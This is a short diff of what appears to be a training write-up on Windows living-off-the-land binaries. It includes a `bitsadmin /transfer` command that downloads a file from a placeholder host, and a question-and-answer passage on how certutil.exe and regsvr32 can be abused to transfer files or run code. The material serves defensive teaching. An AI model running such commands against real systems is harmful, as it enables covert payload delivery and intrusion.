@@ -379,6 +379,7 @@ bitsadmin /transfer myDownloadJob /download /priority normal http://example.com 
 **T1197 - BITS Jobs**
 <h1> Task 3: Questions to Answer </h1>
 ## Which LOLBin can download files without triggering typical firewall alerts?
+
 `certutil.exe` can be abused for file transfer. It is not accurate to say that it is guaranteed to bypass firewall alerts; a firewall can still detect its network traffic. The security advantage is that the activity originates from a legitimate, Microsoft-signed Windows binary rather than an obviously unknown downloader. The LOTL guidance specifically identifies `certutil.exe` and `ldifde.exe` as LOLBins that can be used to upload/download and obfuscate files. 
 
 ## How can regsvr32 execute code without writing files to disk?
